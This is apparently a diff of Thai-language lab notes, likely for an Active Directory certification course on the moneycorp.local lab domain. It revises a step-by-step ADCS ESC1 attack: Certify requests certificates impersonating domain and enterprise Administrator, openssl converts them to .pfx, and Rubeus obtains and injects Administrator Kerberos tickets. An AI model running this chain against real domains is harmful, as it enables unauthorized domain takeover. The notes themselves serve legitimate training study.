@@ -37,40 +37,37 @@ C:\AD\Tools\Certify.exe find /enrolleeSuppliesSubject
 **ขั้นที่ 2 — ขอ Certificate ในชื่อ Administrator**
 
 ```powershell
-C:\AD\Tools\Certify.exe request /ca:mcorp-dc.moneycorp.local\moneycorp-MCORP-DC-CA /template:"HTTPSCertificates" /altname:administrator
+C:\AD\Tools\Certify.exe request /ca:mcorp-dc.moneycorp.local\moneycorp-MCORP-DC-CA /template:HTTPSCertificates /altname:administrator /sid:S-1-5-21-719815819-3726368948-3917688648-500
 ```
 
+**ข้ามโดเมน**
 ```powershell
-C:\AD\Tools\Certify.exe request /ca:mcorp-dc.moneycorp.local\moneycorp-MCORP-DC-CA /template:HTTPSCertificates /altname:administrator /sid:S-1-5-21-719815819-3726368948-3917688648-500 > C:\AD\Tools\esc1.pem
+C:\AD\Tools\Certify.exe request /ca:mcorp-dc.moneycorp.local\moneycorp-MCORP-DC-CA /template:"HTTPSCertificates" /altname:moneycorp.local\administrator /sid:S-1-5-21-335606122-960912869-3279953914-500
 ```
 
-ข้ามโดเมน
-```powershell
-C:\AD\Tools\Certify.exe request /ca:mcorp-dc.moneycorp.local\moneycorp-MCORP-DC-CA /template:HTTPSCertificates /altname:moneycorp.local\administrator /sid:S-1-5-21-335606122-960912869-3279953914-500 > C:\AD\Tools\esc1EA.pem
-```
-
-```powershell
-C:\AD\Tools\Certify.exe request /ca:mcorp-dc.moneycorp.local\moneycorp-MCORP-DC-CA /template:ESC1-User /altname:moneycorp.local\administrator /sid:S-1-5-21-335606122-960912869-3279953914-500 > C:\AD\Tools\esc1user-EA.pem
-```
-→ ได้ **cert.pem** มาครับ
+→ ได้ **cert.pem** มา
 
 **ขั้นที่ 3 — แปลง .pem เป็น .pfx**
 
 ```powershell
-openssl pkcs12 -in C:\AD\Tools\esc1.pem -keyex -CSP "Microsoft Enhanced Cryptographic Provider v1.0" -export -out esc1.pfx
+C:\AD\Tools\openssl\openssl.exe pkcs12 -in C:\AD\Tools\esc1.pem -keyex -CSP "Microsoft Enhanced Cryptographic Provider v1.0" -export -out C:\AD\Tools\esc1-DA.pfx
+```
+
+```powershell
+C:\AD\Tools\openssl\openssl.exe pkcs12 -in C:\AD\Tools\esc1-EA.pem -keyex -CSP "Microsoft Enhanced Cryptographic Provider v1.0" -export -out C:\AD\Tools\esc1-EA.pfx
 ```
 
 → ระหว่างรันจะถามตั้ง Password → ใส่ **SecretPass@123**  
-→ ได้ **esc1.pfx** มาครับ
+→ ได้ **esc1.pfx** มา
 
 **ขั้นที่ 4 — เอา Certificate ไปแลก Kerberos Ticket**
 
 ```powershell
-C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args asktgt /user:administrator /certificate:C:\AD\Tools\esc1.pfx /password:123456 /ptt
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args asktgt /user:administrator /certificate:C:\AD\Tools\esc1-DA.pfx /password:SecretPass@123 /ptt
 ```
 
 ```powershell
-C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args asktgt /user:moneycorp.local\administrator /dc:mcorp-dc.moneycorp.local /certificate:C:\AD\Tools\esc1.pfx /password:123456 /ptt
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args asktgt /user:moneycorp.local\Administrator /dc:mcorp-dc.moneycorp.local /certificate:C:\AD\Tools\esc1-EA.pfx /password:SecretPass@123 /ptt
 ```
 		
 → ได้ TGT ของ Administrator เลยครับ
